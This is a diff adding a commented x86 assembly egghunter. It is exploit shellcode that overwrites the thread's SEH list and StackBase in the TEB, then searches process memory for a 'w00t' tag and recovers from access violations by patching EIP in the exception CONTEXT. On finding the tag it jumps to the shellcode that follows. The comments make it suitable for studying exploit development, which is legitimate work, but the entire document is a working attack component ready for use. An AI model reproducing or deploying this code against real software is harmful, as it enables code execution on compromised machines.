@@ -1,0 +1,55 @@
+start:
+  jmp find_seh_address  ; Find the address of the SEH table
+
+build_exception_record:
+  pop ecx                           ; pop the address of the exception handler into ecx
+  mov eax, 0x74303077               ; move the signature into eax: w00t
+  push ecx                          ; push Handler of the _EXCEPTION_REGISTRATION_RECORD structure
+  push 0xffffffff                   ; push Next of the _EXCEPTION_REGISTRATION_RECORD structure
+  xor ebx, ebx                      ; Zero out ebx
+  mov dword ptr fs:[ebx], esp       ; overwrite ExceptionList in the TEB with a pointer to our custom _EXCEPTION_REGISTRATION_RECORD structure
+  sub ecx, 0x04                     ; Substract 4 from the pointer to our custom _exception_handler, this is needed because the OS checks if the mem address of our _except_handler is higher than the StackBase (this is expected to be true)
+  add ebx, 0x04                     ; Increase EBX by 4
+  mov dword ptr fs:[ebx], ecx       ; Overwrite StackBase in TEB
+
+is_egg:
+  xor ecx, ecx
+  mov cl, 0x2                       ; Move 2 to ECX which will be the counter
+  mov edi, ebx                      ; Move the memory address to be checked in EDI
+  repe scasd                        ; check for our signature, if the page is invalid we trigger an exception and jump to our exception_handler function
+  jne loop_inc_one                  ; If there is no match continue with the next mem page
+  jmp edi                           ; If the signature is found jump to the start of the shellcode
+
+loop_inc_page:
+  or bx, 0x0fff                     ; if page is invalid the exception_handler will update eip to point here and we move to next page
+
+loop_inc_one:
+  inc ebx                           ; increase ebx by one byte to form a page boundary
+  jmp is_egg                        ; Check if the egg is on that page
+
+
+; The signature of the _except_handler function is
+; typedef EXCEPTION_DISPOSITION _except_handler (*PEXCEPTION_ROUTINE) (  
+;    IN PEXCEPTION_RECORD ExceptionRecord,  
+;    IN VOID EstablisherFrame,  
+;    IN OUT PCONTEXT ContextRecord,  
+;    IN OUT PDISPATCHER_CONTEXT DispatcherContext  
+; )
+; Whenever an exception occurs, the operating system will invoke _except_handler and pass the 4 parameters
+; The interesting parameter in this case is ContextRecord, which points to a CONTEXT structure. This structure contains processor-specific register data at the time the exception occurred.
+; At offset 0xB8 from the beginning of the CONTEXT structure the EIP of the instruction that caused the exception can be found
+; This member will be used to restore execution flow to the loop_inc_one function
+; Once this is done the only thing that remain is to prepare EAX with the return value in this case: "ExceptionContinueExecution = 0n0: (From the _EXCEPTION_DISPOSITION enum)
+
+find_seh_address:
+  call build_exception_record       ; call to a higher address to avoid null bytes & push return to obtain egghunter position
+  xor ecx, ecx
+  mov cl, 0x0c                      ; Set ECX to 0x0c
+  mov eax, [esp + ecx]              ; mov into eax the pointer to the CONTEXT structure for our exception (3rd parameter passed)
+  mov cl, 0xb8                      ; mov 0xb8 into ecx which will act as an offset to the eip inside the CONTEXT structure
+  add dword ptr ds:[eax+ecx], 0x06  ; increase the value of eip by 0x06 in our CONTEXT so it points to the "or bx, 0xfff" instruction to increase the memory page
+  pop eax                           ; save return value to eax
+  add esp, 0x10                     ; increase esp to clean the stack for our call
+  push eax                          ; Push EAX back to the stack
+  xor eax, eax                      ; Zero out EAX to simulate ExceptionContinueExecution return
+  ret
